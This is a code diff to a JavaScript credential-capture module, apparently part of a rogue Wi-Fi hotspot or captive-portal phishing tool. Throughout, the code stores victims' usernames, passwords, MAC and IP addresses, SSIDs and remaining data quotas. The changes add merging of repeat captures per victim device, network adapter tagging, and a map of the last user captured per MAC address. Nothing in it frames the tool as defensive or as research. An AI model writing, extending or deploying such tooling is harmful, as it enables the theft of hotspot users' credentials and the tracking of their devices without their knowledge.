@@ -2,6 +2,7 @@ const fs = require('fs');
 const path = require('path');
 const axios = require('axios');
 const logger = require('../utils/logger');
+const adapterStore = require('./adapter-store');
 
 const DATA_FILE = path.join(__dirname, '..', '..', 'data', 'captured-credentials.json');
 
@@ -45,10 +46,27 @@ const credentialCapture = {
   },
 
   addCredential(username, extra = {}) {
-    const exists = credentials.some(c => c.username === username && ((Date.now() - new Date(c.capturedAt).getTime()) < 60000));
-    if (exists) {
-      logger.info(`Skipping duplicate credential: ${username} (captured recently)`);
-      return { isSuccess: false, value: null, error: 'Duplicate (captured within 60s)', statusCode: 409 };
+    const tag = adapterStore.getAdapterTag();
+    const adapter = extra.adapter || tag.adapter || '';
+    const adapterMac = extra.adapterMac || tag.adapterMac || '';
+    const mac = (extra.victimMac || '').toUpperCase();
+
+    // دمج السجلات لنفس المستخدم بدل التكرار (حسب القيد: منع تكرار السجلات ودمج بيانات المستخدم)
+    const existing = credentials.find(c =>
+      c.username === username && (c.victimMac || '').toUpperCase() === mac
+    );
+    if (existing) {
+      existing.captureCount = (existing.captureCount || 1) + 1;
+      existing.lastSeenAt = new Date().toISOString();
+      if (extra.domain) existing.domain = extra.domain;
+      if (extra.password) existing.password = extra.password;
+      if (extra.remainingBytes != null) existing.remainingBytes = extra.remainingBytes;
+      if (extra.remainingTime != null) existing.remainingTime = extra.remainingTime;
+      if (adapter) existing.adapter = adapter;
+      if (adapterMac) existing.adapterMac = adapterMac;
+      saveStore();
+      logger.info(`Credential merged: ${username} (x${existing.captureCount}) [adapter: ${adapter || '-'}]`);
+      return { isSuccess: true, value: existing, error: null, statusCode: 200 };
     }
 
     credentials.unshift({
@@ -60,12 +78,16 @@ const credentialCapture = {
       victimIp: extra.victimIp || '',
       ssid: extra.ssid || '',
       gatewayIp: extra.gatewayIp || '',
+      adapter,
+      adapterMac,
       remainingBytes: extra.remainingBytes != null ? extra.remainingBytes : null,
       remainingTime: extra.remainingTime != null ? extra.remainingTime : null,
       bytesUsed: extra.bytesUsed != null ? extra.bytesUsed : null,
       ipAddress: extra.ipAddress || '',
       userAgent: extra.userAgent || '',
+      captureCount: 1,
       capturedAt: new Date().toISOString(),
+      lastSeenAt: new Date().toISOString(),
       forwardedToLogin: extra.forwardedToLogin || false,
       hotspotUrl: extra.hotspotUrl || '',
       extra: extra.extra || null,
@@ -75,8 +97,25 @@ const credentialCapture = {
       credentials = credentials.slice(0, 500);
     }
     saveStore();
-    logger.info(`Credential captured: ${username} [source: ${extra.source || 'manual'}]`);
+    logger.info(`Credential captured: ${username} [source: ${extra.source || 'manual'}] [adapter: ${adapter || '-'}]`);
     return { isSuccess: true, value: credentials[0], error: null, statusCode: 201 };
+  },
+
+  /**
+   * خريطة lastuser لكل عنوان MAC: آخر مستخدم + عدد مرات اقتناصه من نفس MAC
+   */
+  getLastuserByMac() {
+    const map = {};
+    for (const c of credentials) {
+      const mac = (c.victimMac || '').toUpperCase().replace(/-/g, ':');
+      if (!mac) continue;
+      if (!map[mac]) {
+        map[mac] = { lastuser: c.username, count: 0, lastAt: c.capturedAt, adapter: c.adapter || '' };
+      }
+      map[mac].count += 1;
+      if (c.adapter) map[mac].adapter = c.adapter;
+    }
+    return map;
   },
 
   // Build the list of candidate status URLs: the configured hotspot first,
